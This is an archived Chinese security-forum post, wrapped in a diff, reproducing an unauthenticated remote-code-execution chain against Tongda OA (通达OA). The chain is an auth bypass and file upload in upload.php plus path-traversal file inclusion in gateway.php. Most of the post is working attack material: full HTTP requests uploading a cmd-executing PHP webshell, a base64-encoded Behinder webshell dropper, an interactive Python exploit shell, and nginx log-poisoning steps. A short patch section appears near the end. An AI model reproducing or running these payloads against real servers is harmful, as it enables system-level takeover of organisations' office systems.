@@ -1,0 +1,389 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>通达OA文件上传+文件包含get shell复现</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>通达OA文件上传+文件包含get shell复现</h1>
+
+<div class="meta">
+
+作者：leishianquan
+
+<br>
+
+发布时间：2020-04-29 15:13:59
+
+<br>
+
+浏览：7068
+
+&nbsp;&nbsp;
+
+评论：3
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">通达OA文件上传+文件包含get shell复现</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-04-29 15:13:59</span>
+<span class="meta_comments"><a href="articles-56205.html#comments">3</a></span>
+                        <span class="meta_author"><a href="members-profile-13308.html" title="leishianquan" rel="author" class="article-meta-data"><i class="fa fa-user"></i>leishianquan</a></span>
+                        <span class="meta_eyes">7068</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><strong><font size="4">一、原理</font></strong><br>
+<br>
+<br>
+<font color="Blue">1.文件上传</font><br>
+<br>
+漏洞位置：/ispirit/im/upload.php<br>
+<br>
+(1) 身份绕过<br>
+<br>
+如果设置了P参数，则跳过auth.php：<br>
+ <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/2004291502003c3c1fd20666c4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/2004291502003c3c1fd20666c4.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+(2) 文件上传：<br>
+ <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/20042915022f5c6daaa9a3f073.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/20042915022f5c6daaa9a3f073.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+上传过滤了php，因为通达oa一般使用的是windows，所以可以使用php.绕过。不过由于上传目录不在根目录，所以还是需要进行文件包含。<br>
+<br>
+<font color="Blue">2.文件包含<br>
+</font><br>
+<br>
+漏洞位置：/ispirit/interface/gateway.php（2013版）<br>
+/mac/gateway.php（2017版）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/20042915039f39f8376796b044.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/20042915039f39f8376796b044.png" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+<br>
+<strong><font size="4">二、复现</font><br>
+</strong><br>
+<br>
+<br>
+<font color="Blue">1.版本<br>
+</font><br>
+复现使用版本：通达OA 2017版<br>
+下载地址：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.tongda2000.com%2Fdownload%2F2017.php" target="_blank">http://www.tongda2000.com/download/2017.php</a><br>
+•&nbsp; &nbsp; &nbsp; &nbsp; 不同版本下gateway.php的位置不一样，具体可以下载对应版本的源码查看，将下载地址中的“2017”改为其他年份即可。<br>
+<br>
+<font color="Blue">2.步骤</font><br>
+<br>
+(1) 下载安装<br>
+<br>
+安装好后，网站的php源码进行了zend加密，可以利用在线网站解密后打开：<br>
+•&nbsp; &nbsp; &nbsp; &nbsp; <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdezend.qiling.org%2Ffree.html" target="_blank">http://dezend.qiling.org/free.html</a><br>
+<br>
+(2) 访问/ispirit/im/upload.php<br>
+<br>
+抓包：<div id="code0"><pre><code>GET /ispirit/im/upload.php HTTP/1.1<br>
+Host: 127.0.0.1<br>
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:74.0) Gecko/20100101 Firefox/74.0<br>
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8<br>
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2<br>
+Connection: close<br>
+Cookie: PHPSESSID=r0hk8u3l3htg8kehe3okg0uuv6; KEY_RANDOMDATA=17233<br>
+Upgrade-Insecure-Requests: 1</code></pre></div>将GET改为POST，并添加Content-Type和数据：<div id="code1"><pre><code>POST /ispirit/im/upload.php HTTP/1.1<br>
+Host: 127.0.0.1<br>
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:74.0) Gecko/20100101 Firefox/74.0<br>
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8<br>
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2<br>
+Connection: close<br>
+Cookie: PHPSESSID=r0hk8u3l3htg8kehe3okg0uuv6; KEY_RANDOMDATA=7087<br>
+Upgrade-Insecure-Requests: 1<br>
+Cache-Control: max-age=0<br>
+Content-Length: 556<br>
+Content-Type: multipart/form-data; boundary=--------1673801018<br>
+<br>
+----------1673801018<br>
+Content-Disposition: form-data; name="UPLOAD_MODE"<br>
+<br>
+2<br>
+----------1673801018<br>
+Content-Disposition: form-data; name="P"<br>
+<br>
+123<br>
+----------1673801018<br>
+Content-Disposition: form-data; name="DEST_UID"<br>
+<br>
+2<br>
+----------1673801018<br>
+Content-Disposition: form-data; name="ATTACHMENT"; filename="jpg"<br>
+Content-Type: image/jpeg<br>
+<br>
+&lt;?php<br>
+$command=$_POST['cmd'];<br>
+$wsh = new COM('WScript.shell');<br>
+$exec = $wsh-&gt;exec("cmd /c ".$command);<br>
+$stdout = $exec-&gt;StdOut();<br>
+$stroutput = $stdout-&gt;ReadAll();<br>
+echo $stroutput;<br>
+?&gt;<br>
+----------1673801018--</code></pre></div>response：<div id="code2"><pre><code>HTTP/1.1 200 OK<br>
+Server: nginx<br>
+Date: Sun, 26 Apr 2020 03:24:11 GMT<br>
+Content-Type: text/html; charset=gbk<br>
+Connection: close<br>
+Vary: Accept-Encoding<br>
+Set-Cookie: PHPSESSID=123; path=/<br>
+Expires: Thu, 19 Nov 1981 08:52:00 GMT<br>
+Cache-Control: no-store, no-cache, must-revalidate, post-check=0, pre-check=0<br>
+Pragma: no-cache<br>
+X-Frame-Options: SAMEORIGIN<br>
+Content-Length: 39<br>
+<br>
++OK [vm]2873@2004_1822376441|jpg|0[/vm]</code></pre></div>成功上传截图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/20042915063778ba816c20b024.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/20042915063778ba816c20b024.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp;&nbsp;<br>
+(3) 访问/mac/gateway.php<br>
+<br>
+抓包：<div id="code3"><pre><code>GET /mac/gateway.php HTTP/1.1<br>
+Host: 127.0.0.1<br>
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:74.0) Gecko/20100101 Firefox/74.0<br>
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8<br>
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2<br>
+Connection: close<br>
+Cookie: PHPSESSID=r0hk8u3l3htg8kehe3okg0uuv6; KEY_RANDOMDATA=17233<br>
+Upgrade-Insecure-Requests: 1</code></pre></div>将GET改为POST，并添加Content-Type和数据，注意替换文件名：<div id="code4"><pre><code>POST /mac/gateway.php HTTP/1.1<br>
+Host: 127.0.0.1<br>
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:74.0) Gecko/20100101 Firefox/74.0<br>
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8<br>
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2<br>
+Connection: close<br>
+Cookie: PHPSESSID=r0hk8u3l3htg8kehe3okg0uuv6; KEY_RANDOMDATA=7087<br>
+Upgrade-Insecure-Requests: 1<br>
+Content-Type: application/x-www-form-urlencoded<br>
+Content-Length: 72<br>
+<br>
+json={"url":"/general/../../attach/im/2004/1822376441.jpg"}&amp;cmd=whoami</code></pre></div>response：<div id="code5"><pre><code>HTTP/1.1 200 OK<br>
+Server: nginx<br>
+Date: Sun, 26 Apr 2020 03:28:17 GMT<br>
+Content-Type: text/html; charset=gbk<br>
+Connection: close<br>
+Vary: Accept-Encoding<br>
+X-Frame-Options: SAMEORIGIN<br>
+Content-Length: 21<br>
+<br>
+nt authority\system</code></pre></div>命令执行截图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/20042915076ebe86631655a694.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/20042915076ebe86631655a694.png" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+(4) 上传冰蝎马<br>
+<br>
+将上传文件的内容替换为：<div id="code6"><pre><code>&lt;?php<br>
+$fp = fopen('readme.php', 'w');<br>
+$a = base64_decode("PD9waHAKQGVycm9yX3JlcG9ydGluZygwKTsKc2Vzc2lvbl9zdGFydCgpOwppZiAoaXNzZXQoJF9HRVRbJ3Bhc3MnXSkpCnsKICAgICRrZXk9c3Vic3RyKG1kNSh1bmlxaWQocmFuZCgpKSksMTYpOwogICAgJF9TRVNTSU9OWydrJ109JGtleTsKICAgIHByaW50ICRrZXk7Cn0KZWxzZQp7CiAgICAka2V5PSRfU0VTU0lPTlsnayddOwoJJHBvc3Q9ZmlsZV9nZXRfY29udGVudHMoInBocDovL2lucHV0Iik7CglpZighZXh0ZW5zaW9uX2xvYWRlZCgnb3BlbnNzbCcpKQoJewoJCSR0PSJiYXNlNjRfIi4iZGVjb2RlIjsKCQkkcG9zdD0kdCgkcG9zdC4iIik7CgkJCgkJZm9yKCRpPTA7JGk8c3RybGVuKCRwb3N0KTskaSsrKSB7CiAgICAJCQkgJHBvc3RbJGldID0gJHBvc3RbJGldXiRrZXlbJGkrMSYxNV07IAogICAgCQkJfQoJfQoJZWxzZQoJewoJCSRwb3N0PW9wZW5zc2xfZGVjcnlwdCgkcG9zdCwgIkFFUzEyOCIsICRrZXkpOwoJfQogICAgJGFycj1leHBsb2RlKCd8JywkcG9zdCk7CiAgICAkZnVuYz0kYXJyWzBdOwogICAgJHBhcmFtcz0kYXJyWzFdOwoJY2xhc3MgQ3twdWJsaWMgZnVuY3Rpb24gX19jb25zdHJ1Y3QoJHApIHtldmFsKCRwLiIiKTt9fQoJQG5ldyBDKCRwYXJhbXMpOwp9Cj8+");<br>
+fwrite($fp, $a);<br>
+fclose($fp);<br>
+?&gt;</code></pre></div>上传并进行文件包含后，会在gateway.php的目录下生成一个readme.php的冰蝎马：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/20042915089c89a167fd2a8dd7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/20042915089c89a167fd2a8dd7.png" class="size-full visible animated" width="453px"></a></div><br>
+&nbsp;&nbsp;<br>
+冰蝎成功连接：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/200429150813a8c247e553a972.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/200429150813a8c247e553a972.png" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+<br>
+<font size="4"><strong>三、python3脚本</strong></font><br>
+<br>
+From：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.cnblogs.com%2Fyuyan-sec%2Fp%2F12549237.html" target="_blank">https://www.cnblogs.com/yuyan-sec/p/12549237.html</a><div id="code7"><pre><code>import requests,sys<br>
+<br>
+<br>
+def poc():<br>
+&nbsp; &nbsp; global url<br>
+&nbsp; &nbsp; upload = url+"/ispirit/im/upload.php"<br>
+&nbsp; &nbsp; cmdshell = """<br>
+&nbsp; &nbsp; &lt;?php<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$command=$_POST['cmd'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$wsh = new COM('WScript.shell');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$exec = $wsh-&gt;exec("cmd /c ".$command);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$stdout = $exec-&gt;StdOut();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$stroutput = $stdout-&gt;ReadAll();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo $stroutput;<br>
+&nbsp; &nbsp; ?&gt;<br>
+&nbsp; &nbsp; """<br>
+&nbsp; &nbsp; files = {"ATTACHMENT": cmdshell}<br>
+&nbsp; &nbsp; upload_post = {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"UPLOAD_MODE":2,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"P":123,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"DEST_UID":2<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; r = requests.post(upload,upload_post,files=files)<br>
+&nbsp; &nbsp; path = r.text<br>
+&nbsp; &nbsp; path = path[path.find('@')+1:path.rfind('|')].replace("_","/").replace("|",".")<br>
+&nbsp; &nbsp; return path<br>
+&nbsp; &nbsp; <br>
+def exp():<br>
+&nbsp; &nbsp; global url<br>
+&nbsp; &nbsp; path = poc()<br>
+&nbsp; &nbsp; headers = {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"Content-Type":"application/x-www-form-urlencoded"<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; include = url+"/mac/gateway.php"<br>
+&nbsp; &nbsp; while 1:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;cmd = input("$ ")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;include_post = 'json={"url":"/general/../../attach/im/'+path+'"}&amp;cmd=%s' % cmd<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;req = requests.post(url=include, data=include_post,headers=headers)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print(req.text)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if cmd == 'exit':<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break<br>
+<br>
+if __name__ == '__main__':<br>
+&nbsp; &nbsp; try:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;url = sys.argv[1]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print("""&nbsp; &nbsp;<br>
+<br>
+ ______&nbsp; &nbsp;___&nbsp; &nbsp;____&nbsp; &nbsp; ____&nbsp; &nbsp;&nbsp; &nbsp;___&nbsp; &nbsp;&nbsp;&nbsp;____&nbsp; &nbsp;&nbsp; &nbsp;____&nbsp; &nbsp;&nbsp; &nbsp;__&nbsp; &nbsp; ___ <br>
+|&nbsp; &nbsp;&nbsp; &nbsp;| /&nbsp; &nbsp;\ |&nbsp; &nbsp; \&nbsp;&nbsp;/&nbsp; &nbsp; |&nbsp; &nbsp; |&nbsp; &nbsp;\&nbsp; &nbsp;/&nbsp; &nbsp; |&nbsp; &nbsp; |&nbsp; &nbsp; \&nbsp; &nbsp; /&nbsp;&nbsp;]&nbsp;&nbsp;/&nbsp;&nbsp;_]<br>
+|&nbsp; &nbsp;&nbsp; &nbsp;||&nbsp; &nbsp;&nbsp;&nbsp;||&nbsp;&nbsp;_&nbsp;&nbsp;||&nbsp; &nbsp;__|&nbsp; &nbsp; |&nbsp; &nbsp; \ |&nbsp;&nbsp;o&nbsp;&nbsp;|&nbsp; &nbsp; |&nbsp;&nbsp;D&nbsp;&nbsp;)&nbsp;&nbsp;/&nbsp;&nbsp;/&nbsp;&nbsp;/&nbsp;&nbsp;[_ <br>
+|_|&nbsp;&nbsp;|_||&nbsp;&nbsp;O&nbsp;&nbsp;||&nbsp;&nbsp;|&nbsp;&nbsp;||&nbsp;&nbsp;|&nbsp;&nbsp;|&nbsp; &nbsp; |&nbsp;&nbsp;D&nbsp;&nbsp;||&nbsp; &nbsp;&nbsp;&nbsp;|&nbsp; &nbsp; |&nbsp; &nbsp; /&nbsp;&nbsp;/&nbsp;&nbsp;/&nbsp;&nbsp;|&nbsp; &nbsp; _]<br>
+&nbsp;&nbsp;|&nbsp;&nbsp;|&nbsp;&nbsp;|&nbsp; &nbsp;&nbsp;&nbsp;||&nbsp;&nbsp;|&nbsp;&nbsp;||&nbsp;&nbsp;|_ |&nbsp; &nbsp; |&nbsp; &nbsp;&nbsp;&nbsp;||&nbsp;&nbsp;_&nbsp;&nbsp;|&nbsp; &nbsp; |&nbsp; &nbsp; \ /&nbsp; &nbsp;\_ |&nbsp; &nbsp;[_ <br>
+&nbsp;&nbsp;|&nbsp;&nbsp;|&nbsp;&nbsp;|&nbsp; &nbsp;&nbsp;&nbsp;||&nbsp;&nbsp;|&nbsp;&nbsp;||&nbsp; &nbsp;&nbsp;&nbsp;|&nbsp; &nbsp; |&nbsp; &nbsp;&nbsp;&nbsp;||&nbsp;&nbsp;|&nbsp;&nbsp;|&nbsp; &nbsp; |&nbsp;&nbsp;.&nbsp;&nbsp;\\&nbsp; &nbsp;&nbsp;&nbsp;||&nbsp; &nbsp;&nbsp;&nbsp;|<br>
+&nbsp;&nbsp;|__|&nbsp; &nbsp;\___/ |__|__||___,_|&nbsp; &nbsp; |_____||__|__|&nbsp; &nbsp; |__|\_| \____||_____|<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;""")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# poc()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exp()<br>
+&nbsp; &nbsp; except:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print("ERROR")</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/200429151042e209cb5ad10cc9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/200429151042e209cb5ad10cc9.png" class="size-full visible animated" width="480px"></a></div> <br>
+<br>
+<br>
+<font size="4"><strong>四、修复</strong></font><br>
+<br>
+upload.php中，删掉了else判断，直接包含/auth.php<div id="code8"><pre><code>&lt;?php<br>
+<br>
+if(isset($P) || $P!="")<br>
+{<br>
+&nbsp; &nbsp;ob_start();<br>
+&nbsp; &nbsp;include_once("inc/session.php");<br>
+&nbsp; &nbsp;session_id($P);<br>
+&nbsp; &nbsp;session_start();<br>
+&nbsp; &nbsp;session_write_close();<br>
+}<br>
+<br>
+include_once("./auth.php");</code></pre></div>gateway.php中，url参数过滤了".."<div id="code9"><pre><code>if (strpos($url, "..") !== false) {<br>
+&nbsp; &nbsp; echo _("ERROR URL");<br>
+&nbsp; &nbsp; exit();<br>
+}</code></pre></div>五、利用nginx日志getshell<br>
+<br>
+抓包，发送一句话木马。注意不能直接在浏览器访问，因为符号会被浏览器编码。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/200429151286010f5192a9d79b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/200429151286010f5192a9d79b.png" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+本地测试环境下可以查看nginx日志，发现一句话被记录： <br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/2004291512eb82603aeb83fce9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/2004291512eb82603aeb83fce9.png" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+蚁剑连接地址：<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fmac%2Fgateway.php%3Fjson%3D" target="_blank">http://127.0.0.1/mac/gateway.php?json=</a>{"url":"/general/../../nginx/logs/oa.access.log"}<br>
+ <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/200429151300860934ea5089f4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/200429151300860934ea5089f4.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<br>
+TVC 3</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/33/08_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13308.html"><span>leishianquan</span></a><span class="posts">165篇文章</span><span class="posts">460篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">欢迎关注公众号@雷石安全实验室</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
